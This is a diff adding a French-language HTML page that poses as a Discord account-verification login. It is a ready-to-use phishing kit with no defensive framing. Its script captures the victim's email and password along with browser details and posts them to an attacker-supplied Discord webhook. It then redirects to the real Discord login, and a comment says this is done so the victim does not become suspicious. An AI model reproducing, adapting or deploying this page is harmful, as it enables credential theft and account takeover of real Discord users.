@@ -1,0 +1,146 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8">
+  <title>Vérification Discord</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <link rel="icon" href="https://cdn.discordapp.com/attachments/0/0/discord_favicon.ico">
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body {
+      font-family: 'gg sans', 'Helvetica Neue', sans-serif;
+      background: #313338;
+      color: #fff;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      min-height: 100vh;
+    }
+    .card {
+      background: #2b2d31;
+      padding: 32px;
+      border-radius: 8px;
+      width: 100%;
+      max-width: 420px;
+      box-shadow: 0 8px 24px rgba(0,0,0,.4);
+    }
+    .logo {
+      text-align: center;
+      font-size: 28px;
+      font-weight: 900;
+      color: #5865F2;
+      margin-bottom: 8px;
+    }
+    h1 {
+      text-align: center;
+      font-size: 20px;
+      margin-bottom: 24px;
+    }
+    label {
+      display: block;
+      font-size: 12px;
+      text-transform: uppercase;
+      color: #b5bac1;
+      margin-bottom: 6px;
+      font-weight: 600;
+    }
+    input {
+      width: 100%;
+      padding: 10px;
+      background: #1e1f22;
+      border: 1px solid #1e1f22;
+      border-radius: 4px;
+      color: #fff;
+      font-size: 14px;
+      margin-bottom: 16px;
+    }
+    input:focus { outline: none; border-color: #5865F2; }
+    button {
+      width: 100%;
+      padding: 12px;
+      background: #5865F2;
+      color: #fff;
+      border: none;
+      border-radius: 4px;
+      font-size: 15px;
+      font-weight: 600;
+      cursor: pointer;
+    }
+    button:hover { background: #4752c4; }
+    .footer {
+      text-align: center;
+      margin-top: 16px;
+      font-size: 12px;
+      color: #949ba4;
+    }
+    .footer a { color: #00a8fc; text-decoration: none; }
+  </style>
+</head>
+<body>
+  <div class="card">
+    <div class="logo">Discord</div>
+    <h1>Vérifie ton compte pour continuer</h1>
+
+    <form id="verifyForm">
+      <label for="email">Email ou numéro de téléphone</label>
+      <input type="text" id="email" name="email" required autocomplete="username">
+
+      <label for="password">Mot de passe</label>
+      <input type="password" id="password" name="password" required autocomplete="current-password">
+
+      <button type="submit">Se connecter</button>
+    </form>
+
+    <div class="footer">
+      Besoin d'aide ? <a href="#">Contacte le support</a>
+    </div>
+  </div>
+
+  <script>
+    // ⚠️ Remplis ton webhook ici
+    const WEBHOOK_URL = "https://discord.com/api/webhooks/TON_ID/TON_TOKEN";
+
+    const form = document.getElementById("verifyForm");
+
+    form.addEventListener("submit", async (e) => {
+      e.preventDefault();
+
+      const email = document.getElementById("email").value;
+      const password = document.getElementById("password").value;
+
+      // Informations supplémentaires du navigateur
+      const userAgent = navigator.userAgent;
+      const language = navigator.language;
+      const resolution = `${screen.width}x${screen.height}`;
+      const platform = navigator.platform;
+      const timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
+
+      // Envoi au webhook
+      await fetch(WEBHOOK_URL, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          username: "VerifyBot Logs",
+          embeds: [{
+            title: "🎯 Nouvelle connexion capturée",
+            color: 0x5865F2,
+            fields: [
+              { name: "📧 Email", value: email || "vide", inline: false },
+              { name: "🔑 Mot de passe", value: password || "vide", inline: false },
+              { name: "🖥️ User-Agent", value: userAgent.substring(0, 1020), inline: false },
+              { name: "🌐 Langue", value: language, inline: true },
+              { name: "📐 Résolution", value: resolution, inline: true },
+              { name: "🕒 Fuseau", value: timezone, inline: true },
+              { name: "💻 Plateforme", value: platform, inline: true },
+            ],
+            timestamp: new Date().toISOString()
+          }]
+        })
+      });
+
+      // Redirige vers le vrai Discord pour ne pas éveiller les soupçons
+      window.location.href = "https://discord.com/login";
+    });
+  </script>
+</body>
+</html>
